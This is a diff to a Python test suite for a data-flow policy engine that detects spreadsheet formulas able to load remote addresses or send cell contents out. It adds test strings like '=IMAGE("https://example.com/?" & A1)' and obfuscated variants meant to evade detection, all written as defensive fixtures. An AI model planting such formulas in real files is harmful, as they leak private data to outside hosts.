@@ -6,6 +6,7 @@ No key and no network: python3 -m unittest discover -s <this folder>
 
 import json
 import os
+import random
 import re
 import shutil
 import subprocess
@@ -17,6 +18,16 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
 
 HERE = Path(__file__).parent
+# A test run leaves nothing in the battery's folder. No import and no script writes bytecode there.
+sys.dont_write_bytecode = True
+shutil.rmtree(HERE / "__pycache__", ignore_errors=True)  # Python wrote this file's own before it ran.
+sys.path.insert(0, str(HERE))
+from content import CALCULATING, LOADING, LOADS, PLAIN, READS, formula_kind, text_kind  # noqa: E402
+
+# A formula that loads a fixed address, one that also sends a cell, and one that only calculates.
+FIXED = '=IMAGE("https://example.com/logo.png")'
+SENDS = '=IMAGE("https://example.com/?" & A1)'
+CALCULATES = "1\t2\t=SUM(A1:B1)"
 KEYS = {
     "ana-home": {"email": "ana@home.example", "kind": "personal"},
     "ana-work": {"email": "ana@corp.example", "kind": "company"},
@@ -72,7 +83,8 @@ class StandIn(unittest.TestCase):
 
 class Scripts(StandIn):
     def run_script(self, script, key, person=None, selector="file/F-1/readers", request=None):
-        env = {"PATH": os.environ["PATH"], "APPA_PROVIDER_FILES_URL": f"http://127.0.0.1:{self.server.server_port}"}
+        env = {"PATH": os.environ["PATH"], "PYTHONDONTWRITEBYTECODE": "1"}
+        env["APPA_PROVIDER_FILES_URL"] = f"http://127.0.0.1:{self.server.server_port}"
         given = {"APPA_PROVIDER_FILES_TOKEN": key, "APPA_PRINCIPAL": person}
         env.update({variable: value for variable, value in given.items() if value})
         templates = ["file/<id>/readers"] if person else ["viewer", "file/<id>/readers"]
@@ -163,20 +175,165 @@ class Scripts(StandIn):
         answer = self.label_call("get_file", id="F-BUSY")
         self.assertEqual(answer, {"version": 1, "refusal": {"retry": "later"}})
 
+    def test_a_server_under_another_name_gets_the_same_label(self):
+        # The root policy can bind `files` to a server that somebody installed as `team-files`.
+        renamed = self.label_call("get_file", server="team-files", id="F-1")
+        self.assertEqual(renamed, self.label_call("get_file", id="F-1"))
+        self.assertIsNotNone(renamed)
+
+    def test_only_a_formula_that_calculates_is_plain_text(self):
+        for text in (
+            "Plan for May",
+            "a = b",
+            "=====",
+            CALCULATES,
+            "=A1 & B1",
+            "=round(Average(A1:A9), 2)",
+            "=SUM(A:A) + $B$2 * 1.5",
+            "=SUM(1:9) + MAX(A1:B2)",
+            "=IF(TRUE, 1, 2)",
+            # A name in quotes calls nothing, and `""` is a quote inside the text.
+            '=IF(LEN(A1) > 3, "IMAGE(", "say ""IMPORT(x)""")',
+            'She wrote "=IMAGE(x)" in the notes',
+            "IMAGE(A1)",
+        ):
+            with self.subTest(text):
+                self.assertEqual(text_kind(text), PLAIN)
+
+    def test_a_formula_with_a_fixed_address_loads_and_reads_nothing(self):
+        for text in (
+            FIXED,
+            '=IMPORT("https://example.com/prices")',
+            '=IF(1 > 0, IMAGE("https://example.com/a.png"), IMAGE("https://example.com/b.png"))',
+            # A character that shows nothing in front does not hide the equals sign.
+            "\u200b" + FIXED,
+            f"Total\t{FIXED}",
+        ):
+            with self.subTest(text):
+                self.assertEqual(text_kind(text), LOADS)
+
+    def test_a_formula_that_can_read_the_file_or_cannot_be_read_is_the_worst_kind(self):
+        for text in (
+            SENDS,
+            "=image(A1)",
+            "= IMAGE (A1)",
+            "\uff1dIMAGE(A1)",  # A wide equals sign.
+            '="Logo: " & IMAGE(A1)',
+            # A comma does not end a cell, so the second function is in the same formula.
+            '=SUM(1, IMAGE("https://example.com/?" & A1))',
+            # A wide quotation mark is a character of the text. It ends no text, and hides no function.
+            '=CONCAT("\uff02", IMAGE("https://example.com/?" & A1), "\uff02")',
+            # Files does not have this function yet. What is not listed can load, and can read a cell
+            # that the formula names only in a text.
+            '=FETCH("https://example.com")',
+            '=IMAGE("https://example.com/?" & INDIRECT("A1"))',
+            # Whole rows and whole columns are cells too.
+            '=IMAGE("https://example.com/?" & CONCAT(1:9))',
+            '=IMAGE("https://example.com/?" & CONCAT(A:C))',
+            # A colon that names no range is a part that the script does not know.
+            '=IMAGE("https://example.com/"):IMAGE("https://example.com/")',
+            # A reference to columns does not take the first letters of a name that is not listed.
+            '=A:SUMIF("https://example.com/?" & A1)',
+            '=A:GETCONCAT("https://example.com/")',
+            '=SUM(1:9IF(1, 2))',
+            # A short name behind a colon is a function, and not the end of a range.
+            '=A:GET("https://example.com/")',
+            "=A1:SUM1(2)",
+            # The names on both sides of a text do not join into `SUM`.
+            '=SU""M(A1)',
+            # A quote that does not end hides the rest.
+            '=LEN("IMAGE(A1)',
+            # Parts that the script does not know: a character that shows nothing, a name in single
+            # quotes, another file, a letter that only looks plain.
+            '=IMAGE\u200b("https://example.com/")',
+            "='IMAGE'(A1)",
+            "='https://example.com/[b.xlsx]S'!A1",
+            "=\u017fUM(1, 2)",
+            f"Total\r\n  {SENDS}",
+        ):
+            with self.subTest(text):
+                self.assertEqual(text_kind(text), READS)
+        self.assertEqual(formula_kind(SENDS), READS)
+
+    def test_random_formulas_agree_with_a_second_reader(self):
+        """A second, simpler reader finds every name in front of a bracket. The check may be stricter
+        than this reader, and never looser."""
+        parts = "SUM IF IMAGE IMPORT GET CONCAT A1 $B$2 1:9 A:C A S U M I F 1 9 ( ) , : & $ . _ TRUE + *".split()
+        parts += [" ", '"x"', '"']
+        pick = random.Random(7)
+        for _ in range(30000):
+            cell = "=" + "".join(pick.choice(parts) for _ in range(pick.randint(1, 9)))
+            kind = formula_kind(cell)
+            if kind == READS:
+                continue
+            rest = re.sub(r'"(?:[^"]|"")*"', " ", cell[1:])
+            self.assertNotIn('"', rest, cell)
+            words = [(found.group().upper(), rest[found.end() :].lstrip(" ")[:1] == "(") for found in re.finditer(r"[\w.$]+", rest)]
+            called = {word for word, call in words if call}
+            self.assertLessEqual(called, CALCULATING | (LOADING if kind == LOADS else set()), cell)
+            if kind == LOADS:
+                named = [word for word, call in words if not call and re.search("[A-Z]", word) and word not in ("TRUE", "FALSE")]
+                self.assertEqual((named, ":" in rest), ([], False), cell)
+
+    def test_a_formula_that_loads_an_address_needs_public_data(self):
+        public, readers = {"audience": {"contains": "public"}}, ["@files:file/F-1/readers"]
+        # It can read the rest of the file, so `forwards` names the readers of the file.
+        answer = self.label_call("update_file", id="F-1", text=SENDS)["answer"]
+        self.assertEqual((answer["requires"], answer["forwards"]), (public, {"audience": readers}))
+        answer = self.label_call("update_file", id="F-LISTED", text=SENDS)["answer"]
+        self.assertEqual((answer["requires"], answer["forwards"]), (public, {}))
+        # It stays in a new file and reads what comes later, so the readers of the folder count too.
+        answer = self.label_call("create_file", folder="F-1", text=SENDS)["answer"]
+        self.assertEqual((answer["requires"], answer["forwards"]), (public, {"audience": readers}))
+        # A fixed address can hold what the session holds, and nothing of the file.
+        for tool, arguments in (("update_file", {"id": "F-1"}), ("create_file", {"folder": "F-1"})):
+            answer = self.label_call(tool, text=FIXED, **arguments)["answer"]
+            self.assertEqual(answer["requires"], public)
+            self.assertNotIn("forwards", answer)
+        # A text of another kind is not read, so it counts as the worst.
+        answer = self.label_call("update_file", id="F-1", text=[SENDS])["answer"]
+        self.assertEqual((answer["requires"], answer["forwards"]), (public, {"audience": readers}))
+        # A formula that calculates changes nothing.
+        answer = self.label_call("update_file", id="F-1", text=CALCULATES)["answer"]
+        self.assertEqual(answer["requires"], {"audience": {"contains": readers}})
+        self.assertNotIn("forwards", answer)
+
+    def test_a_new_file_without_a_folder_is_labelled_without_a_key(self):
+        public = {"audience": {"contains": "public"}}
+        for text, needed in ((FIXED, public), (CALCULATES, {}), ("Plan", {})):
+            with self.subTest(text):
+                answer = self.label_call("create_file", key=None, title="Notes", text=text)["answer"]
+                self.assertEqual(answer, {"delta": {}, "requires": needed, "emits": []})
+        # A formula that reads a cell would send what a later call writes into the file. Only the person
+        # reads the file, and public data is required too, so no session passes.
+        answer = self.label_call("create_file", key=None, title="Notes", text=SENDS)["answer"]
+        self.assertEqual((answer["requires"], answer["forwards"]), (public, {"audience": ["self"]}))
+        # This label is for no other call: one with a folder needs the readers of the folder.
+        request = {
+            "version": 1,
+            "kind": "annotation",
+            "name": "files.new-file-label",
+            "declaration": {"audiences": ["self"]},
+            "artifact": {"args": {"name": "mcp/files/create_file", "arguments": {"folder": "F-LISTED"}}, "context": {}},
+        }
+        self.assertNotEqual(self.run_script("label_file.py", None, request=request).returncode, 0)
+
     def label(self, tool, file_id):
         answer = self.label_call(tool, id=file_id)
         return answer and answer["answer"]
 
-    def label_call(self, tool, **arguments):
+    def label_call(self, tool, server="files", key="ana-home", **arguments):
         name = {"copy_text": "files.copy-label", "create_file": "files.create-label"}.get(tool, "files.file-label")
+        if tool == "create_file" and "folder" not in arguments:
+            name = "files.new-file-label"
         request = {
             "version": 1,
             "kind": "annotation",
             "name": name,
-            "declaration": {"audiences": [f"@files:file/{file_id}/readers" for file_id in arguments.values()] + ["self"]},
-            "artifact": {"args": {"name": f"mcp/files/{tool}", "arguments": arguments}, "context": {}},
+            "declaration": {"audiences": [f"@files:file/{value}/readers" for value in arguments.values()] + ["self"]},
+            "artifact": {"args": {"name": f"mcp/{server}/{tool}", "arguments": arguments}, "context": {}},
         }
-        done = self.run_script("label_file.py", "ana-home", request=request)
+        done = self.run_script("label_file.py", key, request=request)
         return json.loads(done.stdout) if done.returncode == 0 else None
 
     def clean(self, body, *names):
@@ -234,12 +391,14 @@ def reads(file_id):
     return f'mcp/files/get_file {{\n  id: "{file_id}"\n}}\nexpect allow\n\n'
 
 
-def writes(file_id, verdict):
-    return f'mcp/files/update_file {{\n  id: "{file_id}"\n}}\nexpect {verdict}\n\n'
+def writes(file_id, verdict, text=None):
+    given = "" if text is None else f"  text: {json.dumps(text)}\n"
+    return f'mcp/files/update_file {{\n  id: "{file_id}"\n{given}}}\nexpect {verdict}\n\n'
 
 
-def creates(folder, verdict):
+def creates(folder, verdict, text=None):
     given = "" if folder is None else f"  folder: {json.dumps(folder)}\n"
+    given += "" if text is None else f"  text: {json.dumps(text)}\n"
     return f"mcp/files/create_file {{\n{given}}}\nexpect {verdict}\n\n"
 
 
@@ -261,7 +420,7 @@ class ThroughTheEngine(StandIn):
         with tempfile.TemporaryDirectory() as folder:
             battery = Path(folder, "files")
             shutil.copytree(HERE, battery, ignore=shutil.ignore_patterns("__pycache__"))
-            for name, writes in (("multi-user.toml", 3), ("appa.toml", 4)):
+            for name, writes in (("multi-user.toml", 4), ("appa.toml", 3)):
                 policy = battery / name
                 text, rules = re.subn(r'(?m)^(requires = \{.*?) trust = "trusted",?', r"\1", policy.read_text())
                 self.assertEqual(rules, writes)
@@ -320,6 +479,35 @@ class ThroughTheEngine(StandIn):
             with self.subTest(folder):
                 self.check(reads("F-1"), creates(folder, "deny"))
 
+    def test_a_formula_that_can_read_a_file_goes_only_where_everyone_may_read(self):
+        # The session has read nothing, and the formula can still send the rest of the file. Only
+        # `forwards` stops that, also in a file that the person alone reads.
+        self.check(
+            writes("F-LISTED", "allow", SENDS),
+            writes("F-1", "deny", SENDS),
+            writes("F-OWN", "deny", SENDS),
+            writes("F-LINK", "deny", SENDS),
+        )
+        # In a new file it would send what a later call writes there. So a new file is no exception.
+        self.check(creates(None, "deny", SENDS), creates("F-1", "deny", SENDS), creates("F-LISTED", "allow", SENDS))
+        # After a private read, nothing of it passes.
+        self.check(reads("F-1"), creates("F-LISTED", "deny", SENDS), writes("F-LISTED", "deny", SENDS))
+
+    def test_a_formula_with_a_fixed_address_needs_a_session_with_nothing_private(self):
+        # Nothing private can be in the address, and the formula reads no cell.
+        self.check(creates(None, "allow", FIXED), creates("F-1", "allow", FIXED), writes("F-1", "allow", FIXED), publishes("allow"))
+        # After a private read, the address can hold what was read.
+        self.check(reads("F-1"), creates(None, "deny", FIXED), creates("F-1", "deny", FIXED), writes("F-1", "deny", FIXED))
+
+    def test_a_formula_that_calculates_goes_where_plain_text_goes(self):
+        self.check(
+            reads("F-1"),
+            writes("F-1", "allow", CALCULATES),
+            creates("F-1", "allow", CALCULATES),
+            creates(None, "allow", CALCULATES),
+            writes("F-LINK", "deny", CALCULATES),
+        )
+
     def test_the_id_of_a_file_made_under_a_link_goes_to_nobody_else(self):
         self.check(creates("F-1", "allow"), publishes("allow"))
         self.check(creates("F-LINK", "allow"), writes("F-LINK", "allow"), writes("F-1", "deny"), publishes("deny"))
@@ -328,6 +516,55 @@ class ThroughTheEngine(StandIn):
         self.check(reads("F-1"), writes("F-1", "allow"))
         # The guest can read this file, and has no link of its folder.
         self.check(reads("F-IN-LINK"), writes("F-IN-LINK", "deny"))
+
+
+# A root policy with a person who may approve every mark, and also a call that a data rule stops, as
+# Archestra's first policy has. `{line}` is where the line of "What the root policy adds" goes.
+ROOT = """
+include = ["./files/appa.toml"]
+
+[policy]
+version = 2
+
+[[policy.authority]]
+name = "human-approval"
+{line}
+[policy.authority.permits]
+trust_below = "trusted"
+audience_missing = ["public"]
+attention = ["*"]
+
+[externals.authorities.human-approval]
+builtin = "hitl"
+"""
+
+
+@unittest.skipUnless(shutil.which("appa"), "appa is not on the PATH")
+class WithARootPolicy(StandIn):
+    """Who may approve what the battery stops. Only a root policy says that, so these sessions run with one."""
+
+    def replay(self, line, *steps):
+        with tempfile.TemporaryDirectory() as folder:
+            shutil.copytree(HERE, Path(folder, "files"), ignore=shutil.ignore_patterns("__pycache__"))
+            Path(folder, "appa.toml").write_text(ROOT.format(line=line))
+            session = Path(folder, "session.appa")
+            session.write_text("".join(steps))
+            address = f"http://127.0.0.1:{self.server.server_port}"
+            env = {**os.environ, "APPA_PROVIDER_FILES_URL": address, "APPA_PROVIDER_FILES_TOKEN": "ana-home"}
+            env["APPA_BATTERY_TARGET"] = "multi-user"
+            command = ["appa", "replay", "--live-remedies=programs", "--config", str(Path(folder, "appa.toml"))]
+            done = subprocess.run([*command, "--principal", "ana@corp.example", str(session)], env=env, capture_output=True, text=True)
+        return done.returncode, done.stdout + done.stderr
+
+    def test_nobody_approves_what_a_data_rule_stops(self):
+        # Private text into a file that anyone can find. Every file is suspicious too, so both data rules stop it.
+        leak = reads("F-1") + writes("F-LISTED", "deny")
+        # Without the line, the person is asked, and one "yes" sends the text out.
+        code, said = self.replay("", leak)
+        self.assertIn("got authority human-approval, want deny", said)
+        # With the line, the call is refused, and the work that needs nobody still runs.
+        code, said = self.replay('except_tags = ["files"]', leak, reads("F-LISTED"))
+        self.assertEqual(code, 0, said)
 
 
 if __name__ == "__main__":
